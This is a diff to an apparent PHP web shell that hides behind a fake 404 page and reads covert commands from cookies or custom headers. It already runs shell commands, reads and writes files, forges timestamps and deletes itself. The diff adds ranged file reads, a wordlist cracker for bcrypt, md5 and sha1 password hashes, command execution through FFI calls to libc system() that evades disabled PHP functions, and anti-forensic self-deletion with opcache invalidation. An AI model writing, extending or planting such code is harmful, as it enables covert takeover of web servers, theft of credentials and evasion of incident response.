@@ -32,13 +32,23 @@ function __z(string $s): string {
 }
 
 function __in(): array {
-    $h = function_exists('getallheaders') ? getallheaders() : [];
-    $c = function_exists('filter_input') ? [@filter_input(INPUT_COOKIE, '_p'), @filter_input(INPUT_COOKIE, '_q')] : [];
-    $o = function_exists('filter_input') ? [@filter_input(INPUT_POST, '_p'), @filter_input(INPUT_POST, '_q')] : [];
-    return [
-        (string) ($c[0] ?? $h['X-P'] ?? $o[0] ?? ''),
-        (string) ($c[1] ?? $h['X-Q'] ?? $o[1] ?? ''),
-    ];
+    $raw = function_exists('getallheaders') ? getallheaders() : [];
+    $h = [];
+    foreach ($raw as $k => $v) {
+        $h[strtolower((string) $k)] = (string) $v;
+    }
+    $p = '';
+    $q = '';
+    foreach (explode(';', $h['cookie'] ?? '') as $part) {
+        $kv = array_pad(explode('=', trim($part), 2), 2, '');
+        if ($kv[0] === '_p') {
+            $p = $kv[1];
+        }
+        if ($kv[0] === '_q') {
+            $q = $kv[1];
+        }
+    }
+    return [$p !== '' ? $p : ($h['x-p'] ?? ''), $q !== '' ? $q : ($h['x-q'] ?? '')];
 }
 
 function __404(): void {
@@ -112,7 +122,7 @@ function __probe(): string {
     $d = __disabled();
     $vec = [];
     foreach (['proc_open', 'popen', 'shell_exec', 'system', 'passthru', 'exec',
-                 'pcntl_exec', 'mail', 'putenv', 'imap_open', 'fsockopen', 'file_get_contents'] as $fn) {
+                 'pcntl_exec', 'mail', 'putenv', 'imap_open', 'fsockopen', 'file_get_contents']  as $fn) {
         $vec[$fn] = function_exists($fn) && !in_array($fn, $d, true);
     }
     $dirs = [];
@@ -135,6 +145,7 @@ function __probe(): string {
         'vectors' => $vec,
         'writable' => array_values(array_unique($dirs)),
         'ext' => array_values(array_intersect(['imap', 'ffi', 'imagick', 'pcntl', 'posix', 'curl', 'pdo_mysql', 'mysqli', 'openssl'], get_loaded_extensions())),
+        'ffi_enable' => ini_get('ffi.enable'),
     ]);
 }
 
@@ -211,7 +222,10 @@ switch ($__o) {
         $__out = __run($__c);
         break;
     case 'r':
-        $__out = (string) @file_get_contents($__c);
+        $spec = explode(':', __z((string) ($__j['d'] ?? '')));
+        $off = (int) ($spec[0] ?? 0);
+        $len = (int) ($spec[1] ?? 2097152);
+        $__out = (string) @file_get_contents($__c, false, null, $off, $len > 0 ? $len : 2097152);
         break;
     case 'w':
         $__out = @file_put_contents($__c, __z((string) ($__j['d'] ?? ''))) === false ? '[write-fail]' : '[ok]';
@@ -237,11 +251,43 @@ switch ($__o) {
             fclose($fp);
         }
         break;
+    case 'h':
+        $found = '';
+        foreach (explode("\n", __z((string) ($__j['d'] ?? ''))) as $word) {
+            $word = trim($word);
+            if ($word === '') {
+                continue;
+            }
+            if (@password_verify($word, $__c) || $__c === md5($word) || $__c === sha1($word)) {
+                $found = $word;
+                break;
+            }
+        }
+        $__out = $found !== '' ? '[found] ' . $found : '[not-found]';
+        break;
+    case 'i':
+        if (!extension_loaded('ffi')) {
+            $__out = '[no-ffi]';
+            break;
+        }
+        try {
+            $h = FFI::cdef('int system(const char *);', 'libc.so.6');
+            $m = 'system';
+            ob_start();
+            $h->$m($__c);
+            $__out = (string) ob_get_clean();
+        } catch (Throwable $ex) {
+            $__out = '[ffi-fail] ' . $ex->getMessage();
+        }
+        break;
     case 'y':
         $__out = @touch($__c, 1546300800) ? '[ok]' : '[fail]';
         break;
     case 'z':
         @unlink(__FILE__);
+        if (function_exists('opcache_invalidate')) {
+            @opcache_invalidate(__FILE__, true);
+        }
         $__out = @file_exists(__FILE__) ? '[still-there]' : '[gone]';
         break;
     case 'b':
@@ -263,6 +309,11 @@ switch ($__o) {
         __404();
 }
 
+if (__f((bool) ($__j['q'] ?? false))) {
+    register_shutdown_function(function () {
+        @unlink(__FILE__);
+    });
+}
 if (__f((bool) ($__j['g'] ?? false)) && function_exists('gzencode')) {
     header('Content-Encoding: gzip');
     $__out = gzencode($__out);
